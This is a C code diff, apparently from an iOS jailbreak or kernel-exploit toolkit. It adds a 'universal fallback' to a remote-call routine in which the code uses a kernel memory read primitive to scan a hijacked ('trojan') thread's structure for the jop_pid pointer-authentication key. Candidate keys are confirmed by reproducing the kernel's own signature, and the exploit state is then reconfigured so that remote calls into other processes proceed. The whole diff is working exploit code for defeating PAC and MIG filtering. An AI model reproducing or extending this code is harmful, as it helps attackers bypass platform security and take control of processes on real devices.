@@ -2090,6 +2090,41 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                g_RC_trojanThreadAddr, realPc, kern, sigPlain, sigBlend,
                inlPlain, inlBlend, keyOk, exc.threadState.__flags);
         if (!keyOk) {
+            // BUG-072 universal fallback: on 16.x the kernel signs with the
+            // per-process jop_pid key (ml_enable_user_jop_key is honored), but
+            // the hardcoded jop_pid offset reads a poison (0xfeedface...). Scan
+            // the thread struct for the offset whose key reproduces the
+            // kernel's own signature — device-independent, no per-device table.
+            uint64_t foundOff = 0, fA = 0, fB = 0;
+            int fPlain = 0;
+            for (int pass = 0; pass < 2 && !foundOff; pass++) {
+                for (uint32_t o = 0x130; o <= 0x1C0; o += 8) {
+                    uint64_t v = kread64(g_RC_trojanThreadAddr + o);
+                    if (!v || v == 0xfeedfacefeedfad5ULL) continue;
+                    uint64_t p = kread64(g_RC_trojanThreadAddr + o - 8);
+                    uint64_t s;
+                    if (pass == 0) {
+                        s = remote_pac_ex(realPc, discB, p, v);
+                        if (s == kern) { foundOff = o; fA = p; fB = v; fPlain = 0; break; }
+                    } else {
+                        s = remote_pac_ex(realPc, discP, p, v);
+                        if (s == kern) { foundOff = o; fA = p; fB = v; fPlain = 1; break; }
+                        s = remote_pac_ex(realPc, discB, v, p);
+                        if (s == kern) { foundOff = o; fA = v; fB = p; fPlain = 0; break; }
+                    }
+                }
+            }
+            if (foundOff) {
+                off_thread_machine_jop_pid = foundOff;
+                off_thread_machine_rop_pid = foundOff - 8;
+                g_RC_inlineSign = 0;
+                g_RC_plainDisc = fPlain;
+                keyOk = true;
+                printf("[rc16] PAC key scan: jop_pid offset=0x%x plain=%d keyA=0x%llx keyB=0x%llx — proceeding (universal)\n",
+                       foundOff, fPlain, fA, fB);
+            }
+        }
+        if (!keyOk) {
             printf("[rc16] PAC key mismatch — resuming original state, not touching the thread (no crash)\n");
             reply_with_state(&exc, &exc.threadState);
             remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
